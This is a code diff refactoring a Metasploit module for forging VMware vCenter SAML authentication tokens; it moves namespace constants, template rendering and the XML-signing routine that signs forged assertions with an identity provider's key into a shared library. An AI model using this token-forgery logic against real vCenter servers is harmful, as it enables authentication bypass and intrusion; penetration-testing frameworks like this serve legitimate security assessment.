@@ -8,18 +8,10 @@ require 'metasploit/framework/credential_collection'
 class MetasploitModule < Msf::Auxiliary
   include Msf::Auxiliary::WmapScanUniqueQuery
   include Msf::Exploit::Remote::HttpClient
+  include Msf::Exploit::Remote::HTTP::VmwareVcenter::Saml
 
-  NS_MAP = {
-    'c14n' => 'http://www.w3.org/2001/10/xml-exc-c14n#',
-    'ds' => 'http://www.w3.org/2000/09/xmldsig#',
-    'saml2' => 'urn:oasis:names:tc:SAML:2.0:assertion',
-    'saml2p' => 'urn:oasis:names:tc:SAML:2.0:protocol',
-    'md' => 'urn:oasis:names:tc:SAML:2.0:metadata',
-    'xsi' => 'http://www.w3.org/2001/XMLSchema-instance',
-    'xs' => 'http://www.w3.org/2001/XMLSchema'
-  }.freeze
-
-  PREFIX_LIST = 'xsd xsi'.freeze
+  NS_MAP = Msf::Exploit::Remote::HTTP::VmwareVcenter::NS_MAP
+  PREFIX_LIST = Msf::Exploit::Remote::HTTP::VmwareVcenter::PREFIX_LIST
 
   def initialize(info = {})
     super(
@@ -236,11 +228,6 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def get_saml_response_template
-    template_path = ::File.join(::Msf::Config.data_directory, 'auxiliary', 'vmware', 'vcenter_forge_saml_token', 'assert.xml.erb')
-    template = ::File.binread(template_path)
-
-    b = binding
-
     context = {
       vcenter_fqdn: vcenter_fqdn,
       vcenter_saml_id: @vcenter_saml_id,
@@ -254,63 +241,14 @@ class MetasploitModule < Msf::Auxiliary
       vcenter_saml_not_after: @vcenter_saml_not_after
     }
 
-    locals = context.collect { |k, _| "#{k} = context[#{k.inspect}]; " }
-    b.eval(locals.join)
-    body = b.eval(Erubi::Engine.new(template).src)
-
-    body.to_s.strip.gsub("\r\n", '').gsub("\n", '').gsub(/>\s*/, '>').gsub(/\s*</, '<')
+    vcenter_saml_template(context)
   end
 
   def sign_vcenter_saml(xml)
-    xmldoc = Nokogiri::XML(xml) do |config|
-      config.options = Nokogiri::XML::ParseOptions::STRICT | Nokogiri::XML::ParseOptions::NONET
-    end
-
-    ds_element = REXML::Element.new('ds:Signature').add_namespace('ds', NS_MAP['ds'])
-    ds_sig_element = ds_element.add_element('ds:SignedInfo')
-    ds_sig_element.add_element('ds:CanonicalizationMethod', { 'Algorithm' => NS_MAP['c14n'] })
-    ds_sig_element.add_element('ds:SignatureMethod', { 'Algorithm' => 'http://www.w3.org/2001/04/xmldsig-more#rsa-sha256' })
-    ds_ref_element = ds_sig_element.add_element('ds:Reference', { 'URI' => "#_#{@vcenter_saml_assert_id}" })
-    ds_tx_element = ds_ref_element.add_element('ds:Transforms')
-    ds_tx_element.add_element('ds:Transform', { 'Algorithm' => 'http://www.w3.org/2000/09/xmldsig#enveloped-signature' })
-    ds_c14_element = ds_tx_element.add_element('ds:Transform', { 'Algorithm' => NS_MAP['c14n'] })
-    ds_c14_element.add_element('ec:InclusiveNamespaces', { 'xmlns:ec' => NS_MAP['c14n'], 'PrefixList' => PREFIX_LIST })
-    ds_ref_element.add_element('ds:DigestMethod', { 'Algorithm' => 'http://www.w3.org/2001/04/xmlenc#sha256' })
-
-    inclusive_namespaces = PREFIX_LIST.split(' ')
-    dest_node = xmldoc.at_xpath('//saml2p:Response/saml2:Assertion', NS_MAP)
-    canon_doc = dest_node.canonicalize(Nokogiri::XML::XML_C14N_EXCLUSIVE_1_0, inclusive_namespaces)
-
-    digest_b64 = Base64.strict_encode64(OpenSSL::Digest::SHA256.digest(canon_doc))
-    ds_ref_element.add_element('ds:DigestValue').text = digest_b64
-
-    noko_sig_element = Nokogiri::XML(ds_element.to_s) do |config|
-      config.options = Nokogiri::XML::ParseOptions::STRICT | Nokogiri::XML::ParseOptions::NONET
-    end
-
-    noko_signed_info_element = noko_sig_element.at_xpath('//ds:Signature/ds:SignedInfo', NS_MAP)
-    c14n_string = noko_signed_info_element.canonicalize(Nokogiri::XML::XML_C14N_EXCLUSIVE_1_0)
-
-    signature = Base64.strict_encode64(@vcenter_saml_idp_key.sign('rsa-sha256', c14n_string))
-    ds_element.add_element('ds:SignatureValue').text = signature
-
-    key_info_element = ds_element.add_element('ds:KeyInfo')
-
-    x509_element = key_info_element.add_element('ds:X509Data')
-    x509_cert_element = x509_element.add_element('ds:X509Certificate')
-    x509_cert_element.text = Base64.strict_encode64(@vcenter_saml_idp_cert.to_der)
-
-    x509_element = key_info_element.add_element('ds:X509Data')
-    x509_cert_element = x509_element.add_element('ds:X509Certificate')
-    x509_cert_element.text = Base64.strict_encode64(@vcenter_saml_ca_cert.to_der)
-
-    noko_signed_signature_element = Nokogiri::XML(ds_element.to_s) do |config|
-      config.options = Nokogiri::XML::ParseOptions::STRICT | Nokogiri::XML::ParseOptions::NONET
-    end
-
-    xmldoc.at_xpath('//saml2:Assertion/saml2:Issuer', NS_MAP).add_next_sibling(noko_signed_signature_element.document.root.to_s)
-
-    xmldoc.document.to_s.strip.gsub("\r\n", '').gsub("\n", '').gsub(/>\s*/, '>').gsub(/\s*</, '<')
+    vcenter_sign_saml(
+      xml, assertion_id: @vcenter_saml_assert_id, key: @vcenter_saml_idp_key,
+           certificate: @vcenter_saml_idp_cert, ca_certificate: @vcenter_saml_ca_cert
+    )
   end
 
   def submit_vcenter_auth(xml)
